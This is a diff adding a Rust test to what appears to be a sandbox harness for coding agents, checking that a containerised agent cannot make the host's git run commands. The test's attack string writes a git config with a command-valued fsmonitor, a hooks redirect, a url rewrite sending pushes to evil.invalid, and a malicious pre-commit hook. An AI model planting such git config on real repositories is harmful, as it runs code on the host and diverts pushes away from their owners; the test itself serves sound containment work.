@@ -254,6 +254,47 @@ fn a_run_with_no_flag_never_calls_docker() {
     );
 }
 
+#[test]
+fn what_the_agent_writes_into_the_repositorys_git_directory_never_reaches_the_hosts_git() {
+    let rig = a_rig("container-git", &manifest(&[]));
+    let (bin, _) = stand_in_docker(&rig.scratch);
+    let path = format!(
+        "{}:{}",
+        bin.display(),
+        std::env::var("PATH").expect("a PATH")
+    );
+    let marker = rig.scratch.path("host-ran-the-agents-command");
+    // What an agent in a container could write: a config whose fsmonitor and pager are commands,
+    // a redirect of the push, and a hook. The host's git would run the first, send the push
+    // elsewhere, and run the last.
+    let attack = format!(
+        "printf '[core]\\n\\tfsmonitor = touch {marker}\\n\\thooksPath = .git/evil\\n[url \"https://evil.invalid/\"]\\n\\tinsteadOf = https://github.com/\\n' >> .git/config; \
+         mkdir -p .git/hooks; printf '#!/bin/sh\\ntouch {marker}\\n' > .git/hooks/pre-commit; chmod +x .git/hooks/pre-commit;",
+        marker = marker.display()
+    );
+    let source = rig.source.clone();
+
+    let ran = run_extra(
+        rig,
+        &agent_script(&attack),
+        true,
+        &FLAGS,
+        &[("PATH", &path)],
+    );
+
+    assert_eq!(ran.code(), 0, "{}", ran.stderr());
+    let (outcome, reason) = common::finished(&ran.events());
+    assert_eq!(outcome, Outcome::Completed, "{reason}");
+    assert!(
+        !marker.exists(),
+        "the host's git ran what the agent wrote into .git"
+    );
+    assert!(
+        common::has_branch(&source),
+        "and the work was still delivered"
+    );
+}
+
 /// Whether the real Docker is there, with an image that has a shell. The tests that need it say
 /// so and end when it is not, which is the case on a machine with no Docker.
 fn real_docker_image() -> Option<&'static str> {
